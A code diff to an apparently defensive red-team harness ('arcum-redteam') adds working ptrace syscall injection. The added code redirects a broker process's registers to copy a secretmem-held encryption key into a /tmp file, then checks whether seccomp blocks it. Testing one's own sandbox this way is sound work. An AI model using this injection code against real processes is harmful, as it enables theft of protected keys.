@@ -3,6 +3,7 @@
 #include <dirent.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <signal.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
@@ -285,10 +286,204 @@ static void write_hold_json(const char *path, pid_t pid, int hold_ms) {
     fclose(out);
 }
 
+/* Find an executable `syscall` instruction (0f 05) in the tracee.
+ * The injected call uses that insn, so seccomp sees a normal libc RIP.
+ */
+static unsigned long find_syscall_insn(pid_t pid) {
+    char path[64];
+    snprintf(path, sizeof path, "/proc/%d/maps", (int)pid);
+    FILE *f = fopen(path, "r");
+    if (!f) return 0;
+    char line[512];
+    unsigned long found = 0;
+    while (fgets(line, sizeof line, f)) {
+        unsigned long start = 0, end = 0;
+        char perms[8] = {0};
+        if (sscanf(line, "%lx-%lx %7s", &start, &end, perms) != 3) continue;
+        if (!strchr(perms, 'x') || !strchr(perms, 'r')) continue;
+        if (strstr(line, "[vdso]") || strstr(line, "[vsyscall]")) continue;
+        size_t len = (size_t)(end - start);
+        if (len == 0 || len > 8u * 1024u * 1024u) continue;
+        uint8_t *buf = malloc(len);
+        if (!buf) continue;
+        int n = read_remote(pid, start, len, buf);
+        if (n > 2) {
+            for (int i = 0; i + 1 < n; i++) {
+                if (buf[i] == 0x0f && buf[i + 1] == 0x05) {
+                    found = start + (unsigned long)i;
+                    break;
+                }
+            }
+        }
+        free(buf);
+        if (found) break;
+    }
+    fclose(f);
+    return found;
+}
+
+static unsigned long find_secret_addr(pid_t pid) {
+    char path[64];
+    snprintf(path, sizeof path, "/proc/%d/maps", (int)pid);
+    FILE *f = fopen(path, "r");
+    if (!f) return 0;
+    char line[512];
+    unsigned long found = 0;
+    while (fgets(line, sizeof line, f)) {
+        if (!strstr(line, "secretmem")) continue;
+        sscanf(line, "%lx", &found);
+        break;
+    }
+    fclose(f);
+    return found;
+}
+
+static int poke_bytes(pid_t pid, unsigned long addr, const void *src, size_t n) {
+    const unsigned char *s = src;
+    unsigned long a = addr & ~7UL;
+    unsigned long end = addr + n;
+    while (a < end) {
+        errno = 0;
+        long old = ptrace(PTRACE_PEEKDATA, pid, (void *)a, NULL);
+        if (errno) return -1;
+        unsigned char b[8];
+        memcpy(b, &old, 8);
+        for (int i = 0; i < 8; i++) {
+            unsigned long cur = a + (unsigned)i;
+            if (cur >= addr && cur < end) b[i] = s[cur - addr];
+        }
+        long v;
+        memcpy(&v, b, 8);
+        if (ptrace(PTRACE_POKEDATA, pid, (void *)a, (void *)v) != 0) return -1;
+        a += 8;
+    }
+    return 0;
+}
+
+/* Run one syscall at `sc` while stopped. Leaves the tracee stopped.
+ * Returns 0 and the raw rax, or -1 if the tracee died or faulted.
+ */
+static int trace_syscall(pid_t pid, unsigned long sc, unsigned long nr, unsigned long a0, unsigned long a1,
+                         unsigned long a2, unsigned long a3, long *ret) {
+    struct user_regs_struct r;
+    if (ptrace(PTRACE_GETREGS, pid, NULL, &r) != 0) return -1;
+    r.rip = sc;
+    r.rax = nr;
+    r.orig_rax = nr;
+    r.rdi = a0;
+    r.rsi = a1;
+    r.rdx = a2;
+    r.r10 = a3;
+    r.r8 = 0;
+    r.r9 = 0;
+    if (ptrace(PTRACE_SETREGS, pid, NULL, &r) != 0) return -1;
+    for (int hop = 0; hop < 4; hop++) {
+        if (ptrace(PTRACE_SYSCALL, pid, NULL, (void *)0) != 0) return -1;
+        int st = 0;
+        if (waitpid(pid, &st, 0) < 0) return -1;
+        if (!WIFSTOPPED(st)) return -1;
+        int sig = WSTOPSIG(st);
+        if (sig != SIGTRAP && sig != SIGSTOP) return -1;
+        if (ptrace(PTRACE_GETREGS, pid, NULL, &r) != 0) return -1;
+        if ((unsigned long)r.rip != sc && (long)r.rax != -ENOSYS) {
+            *ret = (long)r.rax;
+            return 0;
+        }
+    }
+    *ret = (long)r.rax;
+    return 0;
+}
+
+/* Tracer redirects RIP at a real syscall insn.
+ * prctl is on the denylist and must still return -EPERM.
+ * openat/write are not, so the broker can be made to copy secretmem out.
+ * Registers are restored and the tracee is detached either way.
+ */
+static void write_inject_json(const char *path, pid_t pid, const uint8_t dek[32]) {
+    int attach = 0;
+    int alive = 0;
+    int restored = 0;
+    int exfil_match = 0;
+    long prctl_ret = -999;
+    long openat_ret = -999;
+    long write_ret = -999;
+    unsigned long sc = find_syscall_insn(pid);
+    unsigned long secret = find_secret_addr(pid);
+    char exfil[64];
+    snprintf(exfil, sizeof exfil, "/tmp/arcum-exfil-%d", (int)pid);
+    unlink(exfil);
+
+    if (sc && secret && ptrace(PTRACE_ATTACH, pid, NULL, NULL) == 0) {
+        attach = 1;
+        int st = 0;
+        if (waitpid(pid, &st, 0) < 0 || !WIFSTOPPED(st)) {
+            ptrace(PTRACE_DETACH, pid, NULL, NULL);
+        } else {
+            struct user_regs_struct saved;
+            if (ptrace(PTRACE_GETREGS, pid, NULL, &saved) == 0) {
+                unsigned long slot = (saved.rsp - 256) & ~7UL;
+                unsigned char slot_save[64];
+                int have_slot = read_remote(pid, slot, sizeof slot_save, slot_save) == (int)sizeof slot_save;
+                char pbuf[64];
+                snprintf(pbuf, sizeof pbuf, "%s", exfil);
+                if (trace_syscall(pid, sc, __NR_prctl, 2 /* PR_GET_DUMPABLE */, 0, 0, 0, &prctl_ret) == 0 &&
+                    have_slot && poke_bytes(pid, slot, pbuf, strlen(pbuf) + 1) == 0 &&
+                    trace_syscall(pid, sc, __NR_openat, (unsigned long)-100, slot,
+                                  (unsigned long)(O_CREAT | O_WRONLY | O_TRUNC | O_CLOEXEC), 0600, &openat_ret) == 0) {
+                    if (openat_ret >= 0) {
+                        if (trace_syscall(pid, sc, __NR_write, (unsigned long)openat_ret, secret, 32, 0, &write_ret) == 0) {
+                            long cret = 0;
+                            trace_syscall(pid, sc, __NR_close, (unsigned long)openat_ret, 0, 0, 0, &cret);
+                        }
+                    }
+                }
+                if (have_slot) poke_bytes(pid, slot, slot_save, sizeof slot_save);
+                if (ptrace(PTRACE_SETREGS, pid, NULL, &saved) == 0) restored = 1;
+            }
+            if (ptrace(PTRACE_DETACH, pid, NULL, NULL) != 0) restored = 0;
+        }
+    }
+
+    uint8_t got[32];
+    memset(got, 0, sizeof got);
+    int fd = open(exfil, O_RDONLY);
+    int n = -1;
+    if (fd >= 0) {
+        n = (int)read(fd, got, sizeof got);
+        close(fd);
+    }
+    unlink(exfil);
+    if (n == 32 && memcmp(got, dek, 32) == 0) exfil_match = 1;
+    explicit_bzero(got, sizeof got);
+    alive = process_alive(pid);
+
+    FILE *out = fopen(path, "w");
+    if (!out) return;
+    fprintf(out,
+            "{\n"
+            "  \"mode\": \"inject\",\n"
+            "  \"pid\": %d,\n"
+            "  \"ptrace_attach\": %s,\n"
+            "  \"syscall_insn\": \"%s\",\n"
+            "  \"secret_mapped\": %s,\n"
+            "  \"prctl_ret\": %ld,\n"
+            "  \"openat_ret\": %ld,\n"
+            "  \"write_ret\": %ld,\n"
+            "  \"exfil_match\": %s,\n"
+            "  \"regs_restored\": %s,\n"
+            "  \"alive_after\": %s\n"
+            "}\n",
+            (int)pid, attach ? "true" : "false", sc ? "found" : "missing", secret ? "true" : "false", prctl_ret,
+            openat_ret, write_ret, exfil_match ? "true" : "false", restored ? "true" : "false",
+            alive ? "true" : "false");
+    fclose(out);
+}
+
 int main(int argc, char **argv) {
     pid_t pid = 0;
     const char *volume = NULL, *xpriv_path = NULL, *marker = NULL, *runtime = NULL, *json_path = NULL;
     const char *trace_name = "obj";
+    const char *inject_path = NULL;
     int trace_steps = 0;
     int hold_ms = 0;
     for (int i = 1; i < argc; i++) {
@@ -301,15 +496,16 @@ int main(int argc, char **argv) {
         else if (strcmp(argv[i], "--trace-steps") == 0 && i + 1 < argc) trace_steps = atoi(argv[++i]);
         else if (strcmp(argv[i], "--trace-name") == 0 && i + 1 < argc) trace_name = argv[++i];
         else if (strcmp(argv[i], "--hold-trace-ms") == 0 && i + 1 < argc) hold_ms = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--inject") == 0 && i + 1 < argc) inject_path = argv[++i];
         else {
             fprintf(stderr, "unknown arg\n");
             return 1;
         }
     }
-    if (!pid || !json_path) {
+    if (!pid || (!json_path && !inject_path)) {
         fprintf(stderr,
                 "usage: arcum-redteam --pid N --json OUT [--runtime DIR --volume V --x-priv F --marker S]\n"
-                "       [--trace-steps N --trace-name OBJ] [--hold-trace-ms N]\n");
+                "       [--trace-steps N --trace-name OBJ] [--hold-trace-ms N] [--inject OUT]\n");
         return 1;
     }
     if (hold_ms > 0) {
@@ -355,6 +551,17 @@ int main(int argc, char **argv) {
         }
         arcum_cleanse(priv, sizeof priv);
         have_dek = 1;
+    }
+
+    if (inject_path) {
+        if (!have_dek) {
+            fprintf(stderr, "inject needs --volume and --x-priv\n");
+            return 1;
+        }
+        write_inject_json(inject_path, pid, dek);
+        arcum_cleanse(dek, sizeof dek);
+        printf("OK redteam json=%s\n", inject_path);
+        return 0;
     }
 
     int trace_ran = 0;
